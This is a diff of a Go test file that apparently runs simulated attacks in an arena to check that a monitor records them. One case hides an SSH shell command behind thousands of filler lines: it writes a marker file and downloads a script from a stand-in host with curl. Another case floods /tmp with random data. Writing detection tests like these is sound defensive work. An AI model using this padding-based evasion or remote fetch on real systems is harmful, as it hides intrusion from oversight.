@@ -75,7 +75,9 @@ import time; time.sleep(20)" ;;
 			defer c.Close()
 			s, _ := c.NewSession()
 			s.Stdin = strings.NewReader(strings.Repeat(":\n", 5200) + "echo HIDDEN-ACTION > /tmp/hidden; curl -O http://198.51.100.9/hidden.sh\necho done-hidden\n")
-			_, _ = s.CombinedOutput("")
+			if err := s.Shell(); err == nil {
+				_ = s.Wait()
+			}
 		}, after: recorded(attacker, "HIDDEN-ACTION", "http://198.51.100.9/hidden.sh")},
 		{name: "small-samples", do: func(ctx context.Context, a *arena) {
 			once(4, "root", `for n in 16000000 16000000 8000000 4000000 2000000 1000000 500000 100000; do head -c $n /dev/urandom > /tmp/a$n.$RANDOM; done`)(ctx, a)
@@ -297,7 +299,7 @@ func endOfFile(n, k int) func(context.Context, *arena) {
 
 func TestNamesDiffer(t *testing.T) {
 	var l []string
-	for _, x := range attacks() {
+	for _, x := range slices.Concat(attacks(), bombs()) {
 		if slices.Contains(l, x.name) {
 			t.Errorf("two attacks are named %s", x.name)
 		}
